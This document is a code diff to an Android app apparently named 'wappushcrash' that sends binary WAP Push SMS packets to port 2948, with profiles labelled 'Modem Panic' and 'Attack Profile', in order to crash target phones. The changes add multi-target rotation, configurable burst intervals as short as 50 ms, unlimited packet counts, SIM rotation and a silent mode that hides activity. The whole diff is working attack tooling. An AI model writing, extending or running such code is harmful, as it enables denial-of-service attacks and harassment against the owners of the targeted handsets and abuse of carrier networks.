@@ -25,9 +25,12 @@ import android.widget.ArrayAdapter;
 import android.widget.Button;
 import android.widget.EditText;
 import android.widget.Spinner;
+import android.widget.Switch;
 import android.widget.TextView;
 
 import java.text.SimpleDateFormat;
+import java.util.ArrayList;
+import java.util.Arrays;
 import java.util.Date;
 import java.util.List;
 import java.util.Locale;
@@ -41,20 +44,24 @@ public class MainActivity extends Activity {
     private static final String ACTION_SMS_SENT = "com.markb.wappushcrash.SMS_SENT";
     private static final String ACTION_SMS_DELIVERED = "com.markb.wappushcrash.SMS_DELIVERED";
 
-    private EditText phoneInput;
-    private Spinner senderSpinner;
-    private Spinner profileSpinner;
-    private EditText customHexInput;
+    private EditText phoneInput, delayInput, maxPacketsInput, customHexInput;
+    private Spinner senderSpinner, profileSpinner;
+    private Switch silentModeSwitch;
     private TextView status;
-    private Button repeatBtn;
+    private Button repeatBtn, stopBtn;
     private TextView aboutBtn;
+    
     private List<SubscriptionInfo> subs;
+    private List<String> targetList = new ArrayList<>();
+    private int currentTargetIndex = 0;
 
     private boolean isRepeating = false;
     private boolean isBurstMode = false;
     private final Handler repeatHandler = new Handler(Looper.getMainLooper());
     private Runnable repeatRunnable;
     private int repeatCount = 0;
+    private int maxPackets = 0;
+    private long intervalDelay = 1200;
     private int currentSubIndex = 0;
 
     private BroadcastReceiver smsSentReceiver;
@@ -71,6 +78,9 @@ public class MainActivity extends Activity {
         customHexInput = findViewById(R.id.customHexInput);
         status = findViewById(R.id.status);
         aboutBtn = findViewById(R.id.aboutBtn);
+        delayInput = findViewById(R.id.delayInput);
+        maxPacketsInput = findViewById(R.id.maxPacketsInput);
+        silentModeSwitch = findViewById(R.id.silentModeSwitch);
         
         status.setMovementMethod(new ScrollingMovementMethod());
         status.setOnTouchListener((v, event) -> {
@@ -82,7 +92,6 @@ public class MainActivity extends Activity {
             return false;
         });
 
-        // About Dialog Logic
         aboutBtn.setOnClickListener(v -> {
             AlertDialog.Builder builder = new AlertDialog.Builder(MainActivity.this);
             View dialogView = LayoutInflater.from(MainActivity.this).inflate(R.layout.dialog_about, null);
@@ -95,15 +104,13 @@ public class MainActivity extends Activity {
             dialog.show();
         });
 
-        // Show About Dialog on launch
         new Handler(Looper.getMainLooper()).postDelayed(() -> {
-            if (!isFinishing()) {
-                aboutBtn.performClick();
-            }
+            if (!isFinishing()) aboutBtn.performClick();
         }, 300);
 
         Button sendBtn = findViewById(R.id.sendBtn);
         repeatBtn = findViewById(R.id.repeatBtn);
+        stopBtn = findViewById(R.id.stopBtn);
 
         sendBtn.setOnClickListener(v -> sendCrashSms());
         repeatBtn.setOnClickListener(v -> toggleRepeat(false));
@@ -111,6 +118,7 @@ public class MainActivity extends Activity {
             toggleRepeat(true);
             return true;
         });
+        stopBtn.setOnClickListener(v -> stopRepeating());
 
         String[] profiles = {
             "WAP Push Port 2948 (Modem Panic)",
@@ -123,11 +131,8 @@ public class MainActivity extends Activity {
         smsSentReceiver = new BroadcastReceiver() {
             @Override
             public void onReceive(Context context, Intent intent) {
-                String ts = new SimpleDateFormat("HH:mm:ss.SSS", Locale.US).format(new Date());
-                if (getResultCode() == Activity.RESULT_OK) {
-                    appendLog("[" + ts + "] [✓] RADIO STACK: SMS Dispatch Confirmed");
-                } else {
-                    appendLog("[" + ts + "] [X] RADIO STACK: Send Failed (Result: " + getResultCode() + ")");
+                if (getResultCode() != Activity.RESULT_OK) {
+                    appendLog("[X] RADIO STACK: Send Failed (" + getResultCode() + ")");
                 }
             }
         };
@@ -135,11 +140,8 @@ public class MainActivity extends Activity {
         smsDeliveredReceiver = new BroadcastReceiver() {
             @Override
             public void onReceive(Context context, Intent intent) {
-                String ts = new SimpleDateFormat("HH:mm:ss.SSS", Locale.US).format(new Date());
                 if (getResultCode() == Activity.RESULT_OK) {
-                    appendLog("[" + ts + "] [!] CARRIER ACK: WAP PUSH DELIVERED TO TARGET HANDSET");
-                } else {
-                    appendLog("[" + ts + "] [?] Carrier Delivery Pending / Unconfirmed (Result: " + getResultCode() + ")");
+                    appendLog("[!] CARRIER ACK: DELIVERED");
                 }
             }
         };
@@ -158,11 +160,28 @@ public class MainActivity extends Activity {
         populateSubs();
     }
 
+    private void parseTargets() {
+        String input = phoneInput.getText().toString().trim();
+        targetList.clear();
+        if (input.isEmpty()) return;
+        String[] parts = input.split(",");
+        for (String p : parts) {
+            String clean = p.trim();
+            if (!clean.isEmpty()) targetList.add(clean);
+        }
+        currentTargetIndex = 0;
+    }
+
+    private String getNextTarget() {
+        if (targetList.isEmpty()) return "";
+        String target = targetList.get(currentTargetIndex);
+        currentTargetIndex = (currentTargetIndex + 1) % targetList.size();
+        return target;
+    }
+
     private byte[] getActivePdu() {
         String customHex = customHexInput.getText().toString().trim();
-        if (!customHex.isEmpty()) {
-            return parseHexBytes(customHex);
-        }
+        if (!customHex.isEmpty()) return parseHexBytes(customHex);
         return PRESET_PDUS[0];
     }
 
@@ -172,31 +191,15 @@ public class MainActivity extends Activity {
         if (clean.length() % 2 != 0) clean = "0" + clean;
         byte[] data = new byte[clean.length() / 2];
         for (int i = 0; i < data.length; i++) {
-            try {
-                data[i] = (byte) Integer.parseInt(clean.substring(i * 2, i * 2 + 2), 16);
-            } catch (Exception ignored) {}
+            try { data[i] = (byte) Integer.parseInt(clean.substring(i * 2, i * 2 + 2), 16); } catch (Exception ignored) {}
         }
         return data.length > 0 ? data : PRESET_PDUS[0];
     }
 
-    private String bytesToHex(byte[] bytes) {
-        StringBuilder sb = new StringBuilder();
-        for (byte b : bytes) {
-            sb.append(String.format("%02X ", b));
-        }
-        return sb.toString().trim();
-    }
-
-    private void setLog(String message) {
-        status.setText(message);
-        scrollToBottom();
-    }
-
     private void appendLog(String message) {
+        if (silentModeSwitch.isChecked() && isRepeating) return; // Skip live logs in silent mode
         status.append("\n" + message);
-        if (isRepeating) {
-            scrollToBottom();
-        }
+        if (isRepeating) scrollToBottom();
     }
 
     private void scrollToBottom() {
@@ -219,10 +222,7 @@ public class MainActivity extends Activity {
     }
 
     @Override
-    protected void onPause() {
-        super.onPause();
-        stopRepeating();
-    }
+    protected void onPause() { super.onPause(); stopRepeating(); }
 
     @Override
     public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
@@ -234,54 +234,38 @@ public class MainActivity extends Activity {
         try {
             SubscriptionManager sm = (SubscriptionManager) getSystemService(Context.TELEPHONY_SUBSCRIPTION_SERVICE);
             if (sm == null) return;
-
-            if (checkSelfPermission(Manifest.permission.READ_PHONE_STATE) != PackageManager.PERMISSION_GRANTED) {
-                setLog("Grant READ_PHONE_STATE for SIM enumeration.");
-                return;
-            }
-
+            if (checkSelfPermission(Manifest.permission.READ_PHONE_STATE) != PackageManager.PERMISSION_GRANTED) return;
             subs = sm.getActiveSubscriptionInfoList();
-            if (subs == null || subs.isEmpty()) {
-                setLog("No active SIMs found.");
-                return;
-            }
+            if (subs == null || subs.isEmpty()) return;
 
             String[] items = new String[subs.size()];
             for (int i = 0; i < subs.size(); i++) {
                 SubscriptionInfo s = subs.get(i);
-                items[i] = "subId " + s.getSubscriptionId() + " — " + s.getDisplayName() + " (slot " + s.getSimSlotIndex() + ")";
+                items[i] = "subId " + s.getSubscriptionId() + " — " + s.getDisplayName();
             }
             ArrayAdapter<String> adapter = new ArrayAdapter<>(this, android.R.layout.simple_spinner_item, items);
             adapter.setDropDownViewResource(android.R.layout.simple_spinner_dropdown_item);
             senderSpinner.setAdapter(adapter);
-
-            setLog("System initialized. Telephony radio ready. Awaiting command.");
-        } catch (Exception e) {
-            setLog("SIM load error: " + e.getMessage());
-        }
+            status.setText("System ready.");
+        } catch (Exception e) { status.setText("SIM error: " + e.getMessage()); }
     }
 
     private void toggleRepeat(boolean burst) {
-        if (isRepeating) {
-            stopRepeating();
-        } else {
-            startRepeating(burst);
-        }
+        if (isRepeating) stopRepeating();
+        else startRepeating(burst);
     }
 
     private void startRepeating(boolean burst) {
-        String dest = phoneInput.getText().toString().trim();
-        if (dest.isEmpty()) {
-            setLog("Enter target phone number first.");
-            return;
-        }
-        if (checkSelfPermission(Manifest.permission.SEND_SMS) != PackageManager.PERMISSION_GRANTED) {
-            setLog("SEND_SMS not granted.");
-            return;
-        }
-        if (subs == null || subs.isEmpty()) {
-            setLog("No SIM info available — re-grant READ_PHONE_STATE.");
-            return;
+        parseTargets();
+        if (targetList.isEmpty()) { status.setText("Enter target phone number(s)."); return; }
+        if (checkSelfPermission(Manifest.permission.SEND_SMS) != PackageManager.PERMISSION_GRANTED) return;
+        
+        try {
+            intervalDelay = Long.parseLong(delayInput.getText().toString().trim());
+            maxPackets = Integer.parseInt(maxPacketsInput.getText().toString().trim());
+        } catch (NumberFormatException e) {
+            intervalDelay = burst ? 50 : 1200;
+            maxPackets = 0;
         }
 
         isRepeating = true;
@@ -289,25 +273,24 @@ public class MainActivity extends Activity {
         repeatCount = 0;
         currentSubIndex = 0;
         
-        long interval = isBurstMode ? 50 : 1200;
-        repeatBtn.setText(isBurstMode ? "BURST ACTIVE" : "STOP");
-
-        setLog("[ >>> " + (isBurstMode ? "BURST" : "REPEAT") + " SIGNAL STREAM ACTIVE <<< ]\n" +
-                "  Target MSISDN: " + dest + "\n" +
-                "  Interval: " + interval + "ms\n" +
-                "  Mode: " + (isBurstMode ? "Burst (SIM Rotation ON)" : "Standard"));
+        repeatBtn.setText(isBurstMode ? "BURST" : "STOP");
+        status.setText("[STREAM ACTIVE] Delay: " + intervalDelay + "ms | Max: " + (maxPackets == 0 ? "Inf" : maxPackets));
 
         repeatRunnable = new Runnable() {
             @Override
             public void run() {
                 if (!isRepeating) return;
-                boolean success = executeSend(false);
+                if (maxPackets > 0 && repeatCount >= maxPackets) {
+                    appendLog("[!] Max packets reached. Auto-stopping.");
+                    stopRepeating();
+                    return;
+                }
+                boolean success = executeSend(false, getNextTarget());
                 if (success) {
                     repeatCount++;
-                    String ts = new SimpleDateFormat("HH:mm:ss.SSS", Locale.US).format(new Date());
-                    appendLog("[" + ts + "] Packet #" + repeatCount + " dispatched (SubId: " + getCurrentSubId() + ")");
+                    appendLog("Packet #" + repeatCount + " -> " + getNextTarget());
                 }
-                repeatHandler.postDelayed(this, interval);
+                repeatHandler.postDelayed(this, intervalDelay);
             }
         };
         repeatHandler.post(repeatRunnable);
@@ -327,70 +310,37 @@ public class MainActivity extends Activity {
     private void stopRepeating() {
         if (!isRepeating) return;
         isRepeating = false;
-        if (repeatRunnable != null) {
-            repeatHandler.removeCallbacks(repeatRunnable);
-        }
-        if (repeatBtn != null) {
-            repeatBtn.setText("REPEAT");
-        }
-        appendLog("[ STREAM HALTED. Total Packets Dispatched: " + repeatCount + " ]");
+        if (repeatRunnable != null) repeatHandler.removeCallbacks(repeatRunnable);
+        repeatBtn.setText("REPEAT");
+        appendLog("[STREAM HALTED] Total: " + repeatCount);
     }
 
     private void sendCrashSms() {
-        executeSend(true);
+        parseTargets();
+        if (targetList.isEmpty()) { status.setText("Enter target phone number(s)."); return; }
+        executeSend(true, targetList.get(0));
     }
 
-    private boolean executeSend(boolean updateStatus) {
-        String dest = phoneInput.getText().toString().trim();
-        if (dest.isEmpty()) {
-            if (updateStatus) setLog("Enter target phone number first.");
-            return false;
-        }
-        if (checkSelfPermission(Manifest.permission.SEND_SMS) != PackageManager.PERMISSION_GRANTED) {
-            if (updateStatus) setLog("SEND_SMS not granted.");
-            return false;
-        }
-        if (subs == null || subs.isEmpty()) {
-            if (updateStatus) setLog("No SIM info available — re-grant READ_PHONE_STATE.");
-            return false;
-        }
+    private boolean executeSend(boolean updateStatus, String dest) {
+        if (dest.isEmpty()) return false;
         try {
             int subId = getCurrentSubId();
-            SubscriptionInfo subInfo = subs.get(currentSubIndex);
-            int slotIdx = subInfo.getSimSlotIndex();
-            CharSequence carrierName = subInfo.getDisplayName();
-
             byte[] pdu = getActivePdu();
-            int pduPort = 2948;
 
             PendingIntent sentPI = PendingIntent.getBroadcast(this, 0, new Intent(ACTION_SMS_SENT), PendingIntent.FLAG_IMMUTABLE);
             PendingIntent deliveredPI = PendingIntent.getBroadcast(this, 0, new Intent(ACTION_SMS_DELIVERED), PendingIntent.FLAG_IMMUTABLE);
 
             SmsManager mgr = getSystemService(SmsManager.class).createForSubscriptionId(subId);
-            mgr.sendDataMessage(dest, null, (short) pduPort, pdu, sentPI, deliveredPI);
+            mgr.sendDataMessage(dest, null, (short) 2948, pdu, sentPI, deliveredPI);
 
-            Vibrator vibrator = getSystemService(Vibrator.class);
-            if (vibrator != null && updateStatus) {
-                vibrator.vibrate(VibrationEffect.createOneShot(250, VibrationEffect.DEFAULT_AMPLITUDE));
-            }
-
-            if (updateStatus) {
-                String ts = new SimpleDateFormat("yyyy-MM-dd HH:mm:ss.SSS", Locale.US).format(new Date());
-                String profileName = profileSpinner.getSelectedItem().toString();
-                setLog("[" + ts + "] TELEMETRY DISPATCH\n" +
-                        "  Target MSISDN: " + dest + "\n" +
-                        "  Transmitter SIM: " + carrierName + " (subId " + subId + ", slot " + slotIdx + ")\n" +
-                        "  Attack Profile: " + profileName + "\n" +
-                        "  Port: " + pduPort + "\n" +
-                        "  PDU Hex: " + bytesToHex(pdu) + "\n" +
-                        "  Status: Dispatched to Radio Layer. Awaiting carrier delivery receipt...");
+            if (!silentModeSwitch.isChecked() && updateStatus) {
+                Vibrator vibrator = getSystemService(Vibrator.class);
+                if (vibrator != null) vibrator.vibrate(VibrationEffect.createOneShot(250, VibrationEffect.DEFAULT_AMPLITUDE));
+                status.setText("Dispatched to " + dest + " via SubId " + subId);
             }
             return true;
-        } catch (SecurityException e) {
-            if (updateStatus) setLog("SecurityException on send: " + e.getMessage());
-            return false;
         } catch (Exception e) {
-            if (updateStatus) setLog("Send error: " + e.getMessage());
+            if (updateStatus) status.setText("Send error: " + e.getMessage());
             return false;
         }
     }
